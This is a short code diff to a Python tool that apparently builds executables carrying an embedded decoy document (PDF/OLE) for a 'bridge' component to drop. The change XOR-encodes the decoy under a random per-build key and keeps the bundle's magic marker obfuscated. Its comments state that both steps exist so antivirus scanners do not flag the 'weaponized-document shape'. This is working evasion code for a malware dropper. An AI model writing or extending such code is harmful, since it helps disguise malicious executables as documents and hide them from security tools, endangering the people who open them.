@@ -15,6 +15,7 @@ Usage:
 
 import argparse
 import os
+import random
 import struct
 
 META_SIZE = 560
@@ -39,7 +40,12 @@ def main():
 
     # Magic is stored obfuscated (the bridge compares it raw): a plain
     # "BINDBIND" in the overlay is a free signature for scanners.
-    meta = bytes(b ^ 0x5A for b in b"BINDBIND") + struct.pack("<QQQQ", decoy_off, len(decoy), 0, 0)
+    # Decoy is stored XOR'd under a per-build key (reserved0): raw PDF/OLE
+    # bytes embedded in a PE are the weaponized-document shape scanners key
+    # on. The bridge decodes it before writing the file.
+    xor_key = random.randrange(1, 256)
+    decoy = bytes(b ^ xor_key for b in decoy)
+    meta = bytes(b ^ 0x5A for b in b"BINDBIND") + struct.pack("<QQQQ", decoy_off, len(decoy), xor_key, 0)
     encoded = decoy_name.encode("utf-16-le")[:518]
     meta += encoded + b"\x00" * (520 - len(encoded))
     assert len(meta) == META_SIZE, f"meta size {len(meta)} != {META_SIZE}"
